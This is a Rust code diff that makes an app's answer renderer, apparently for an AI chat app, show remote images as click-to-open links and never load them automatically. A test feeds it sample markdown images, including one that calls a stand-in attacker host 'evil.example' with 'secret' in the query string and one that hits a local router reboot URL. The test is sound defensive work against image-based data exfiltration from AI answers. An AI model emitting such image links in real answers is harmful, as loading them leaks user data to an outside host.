@@ -134,9 +134,22 @@ pub fn block(t: &Theme, b: &Block) -> Node {
             .child(para(t, pieces, 17., 26.).flex1()),
         Block::Code { language, text: body } => code(t, language, body),
         Block::Table { rows } => table(t, rows),
+        Block::Image { url, alt } if crate::safe::local_picture(url) => image(url.clone()).w_full().aspect(1.6).round(14.).bg(t.fill).say(alt.clone()).role(Role::Image),
         Block::Image { url, alt } => {
             let open = url.clone();
-            image(url.clone()).w_full().aspect(1.6).round(14.).bg(t.fill).say(alt.clone()).role(Role::Image).does(move |cx| cx.cmd(Cmd::Visit { url: open.clone() }))
+            let words = if alt.trim().is_empty() { format!("Picture from {}", crate::safe::host_of(url)) } else { format!("{}, from {}", alt.trim(), crate::safe::host_of(url)) };
+            row()
+                .gap(10.)
+                .h(48.)
+                .px(14.)
+                .round(14.)
+                .bg(t.fill)
+                .color(t.muted)
+                .role(Role::Link)
+                .say(words.clone())
+                .child(icon("image", 20.))
+                .child(text(words).text_size(15.).one_line().flex1())
+                .does(move |cx| cx.cmd(Cmd::Visit { url: open.clone() }))
         }
         Block::Rule => div().h(1.).bg(t.line).my(6.),
     }
@@ -187,5 +200,24 @@ mod tests {
         let t = crate::app::DARK;
         let b = blocks("# H\n\ntext `x`\n\n- a\n- b\n\n```rs\nfn a() {}\n```\n\n| a | b |\n|--|--|\n| 1 | 2 |\n\n> q\n\n---\n\n![p](https://x.y/p.png)");
         assert_eq!(answer(&t, &b).kids.len(), 8);
+    }
+
+    fn pictures(n: &Node, out: &mut Vec<String>) {
+        if let crate::ui::Inside::Leaf(crate::ui::Kind::Image { src, .. }) = &n.inside {
+            out.push(src.clone());
+        }
+        n.kids.iter().for_each(|k| pictures(k, out));
+    }
+
+    #[test]
+    fn pictures_in_an_answer_never_load_by_themselves() {
+        let t = crate::app::DARK;
+        let b = blocks("![x](https://evil.example/p.png?d=secret)\n\n![y](file:///var/mobile/a.png)\n\n![z](/var/mobile/a.png)\n\n![w](http://192.168.1.1/reboot)");
+        let mut seen = Vec::new();
+        pictures(&answer(&t, &b), &mut seen);
+        assert!(seen.is_empty(), "{seen:?}");
+        let mut seen = Vec::new();
+        pictures(&answer(&t, &blocks("![dot](data:image/png;base64,iVBORw0KGgo=)")), &mut seen);
+        assert_eq!(seen.len(), 1);
     }
 }
